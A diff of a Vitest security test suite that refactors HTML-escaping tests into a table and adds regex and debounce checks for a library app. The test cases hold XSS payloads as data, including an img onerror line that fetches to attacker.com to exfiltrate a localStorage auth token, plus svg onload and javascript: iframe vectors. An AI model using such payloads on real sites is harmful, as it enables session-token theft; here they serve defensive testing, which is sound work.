@@ -23,38 +23,59 @@ vi.mock('@/api/library', () => ({
 
 describe('TASK-89 / SEC-005: Security Sanitization & Tauri Hardening', () => {
   describe('1. HTML Entity Escaping (escapeHtml)', () => {
-    it('neutralizes malicious <script> tags and executable scripts', () => {
-      const payload = "<script>alert('XSS')</script>"
-      const sanitized = escapeHtml(payload)
-      expect(sanitized).toBe('&lt;script&gt;alert(&#39;XSS&#39;)&lt;/script&gt;')
-      expect(sanitized).not.toContain('<script>')
-      expect(sanitized).not.toContain('</script>')
-    })
+    const escapeCases: Array<{
+      name: string
+      payload: string
+      assert: (escaped: string) => void
+    }> = [
+      {
+        name: 'malicious <script> tags and executable scripts',
+        payload: "<script>alert('XSS')</script>",
+        assert: (escaped) => {
+          expect(escaped).toBe('&lt;script&gt;alert(&#39;XSS&#39;)&lt;/script&gt;')
+          expect(escaped).not.toContain('<script>')
+          expect(escaped).not.toContain('</script>')
+        },
+      },
+      {
+        name: '<img> with onerror payloads by escaping tag delimiters into entities',
+        payload: '<img src="invalid" onerror="fetch(\'https://attacker.com/steal?token=\' + localStorage.getItem(\'auth\'))">',
+        assert: (escaped) => {
+          expect(escaped).not.toContain('<img')
+          expect(escaped).toContain('&lt;img')
+          expect(escaped).toContain('&quot;')
+          expect(escaped).toContain('&#39;')
+        },
+      },
+      {
+        name: 'dangerous HTML attributes and control characters (&, <, >, ", \')',
+        payload: '<div class="alert" data-val=\'test\' & "quotes">',
+        assert: (escaped) => {
+          expect(escaped).toBe('&lt;div class=&quot;alert&quot; data-val=&#39;test&#39; &amp; &quot;quotes&quot;&gt;')
+          expect(escaped).not.toContain('<')
+          expect(escaped).not.toContain('>')
+          expect(escaped).not.toContain('"')
+          expect(escaped).not.toContain("'")
+        },
+      },
+      {
+        name: 'SVG vector injections',
+        payload: '<svg onload="alert(document.domain)">',
+        assert: (escaped) => {
+          expect(escaped).toBe('&lt;svg onload=&quot;alert(document.domain)&quot;&gt;')
+        },
+      },
+      {
+        name: 'iframe vector injections',
+        payload: '<iframe src="javascript:alert(1)"></iframe>',
+        assert: (escaped) => {
+          expect(escaped).toBe('&lt;iframe src=&quot;javascript:alert(1)&quot;&gt;&lt;/iframe&gt;')
+        },
+      },
+    ]
 
-    it('neutralizes <img> with onerror payloads by escaping tag delimiters into entities', () => {
-      const payload = '<img src="invalid" onerror="fetch(\'https://attacker.com/steal?token=\' + localStorage.getItem(\'auth\'))">'
-      const sanitized = escapeHtml(payload)
-      expect(sanitized).not.toContain('<img')
-      expect(sanitized).toContain('&lt;img')
-      expect(sanitized).toContain('&quot;')
-      expect(sanitized).toContain('&#39;')
-    })
-
-    it('neutralizes dangerous HTML attributes and control characters (&, <, >, ", \')', () => {
-      const input = '<div class="alert" data-val=\'test\' & "quotes">'
-      const escaped = escapeHtml(input)
-      expect(escaped).toBe('&lt;div class=&quot;alert&quot; data-val=&#39;test&#39; &amp; &quot;quotes&quot;&gt;')
-      expect(escaped).not.toContain('<')
-      expect(escaped).not.toContain('>')
-      expect(escaped).not.toContain('"')
-      expect(escaped).not.toContain("'")
-    })
-
-    it('neutralizes SVG and iframe vector injections', () => {
-      const svg = '<svg onload="alert(document.domain)">'
-      const iframe = '<iframe src="javascript:alert(1)"></iframe>'
-      expect(escapeHtml(svg)).toBe('&lt;svg onload=&quot;alert(document.domain)&quot;&gt;')
-      expect(escapeHtml(iframe)).toBe('&lt;iframe src=&quot;javascript:alert(1)&quot;&gt;&lt;/iframe&gt;')
+    it.each(escapeCases)('neutralizes $name', ({ payload, assert }) => {
+      assert(escapeHtml(payload))
     })
   })
 
@@ -84,6 +105,9 @@ describe('TASK-89 / SEC-005: Security Sanitization & Tauri Hardening', () => {
     it('handles regex special metacharacters without throwing SyntaxError or ReDoS', () => {
       const text = 'Track [Special Edition] (feat. Artist) + Bonus & More \\ C:\\'
       const dangerousQueries = ['[', ']', '*', '+', '(', ')', '?', '\\', '^', '$', '{', '}', '|', '[a-z', '.*']
+
+      // '[' is a literal, not a character class: no match, no <mark>, text intact.
+      expect(highlightMatch('Track Special Edition', '[')).toBe('Track Special Edition')
 
       for (const q of dangerousQueries) {
         expect(() => highlightMatch(text, q)).not.toThrow()
@@ -131,12 +155,15 @@ describe('TASK-89 / SEC-005: Security Sanitization & Tauri Hardening', () => {
 
       const input = document.body.querySelector('input')
       expect(input).not.toBeNull()
-      input!.value = 'Cyberpunk'
-      input!.dispatchEvent(new Event('input'))
-      await flushPromises()
-
-      // Wait for debounce timer
-      await new Promise((resolve) => setTimeout(resolve, 350))
+      vi.useFakeTimers()
+      try {
+        input!.value = 'Cyberpunk'
+        input!.dispatchEvent(new Event('input'))
+        // Advance the debounce window without waiting in real time.
+        await vi.advanceTimersByTimeAsync(350)
+      } finally {
+        vi.useRealTimers()
+      }
       await flushPromises()
 
       const html = document.body.innerHTML
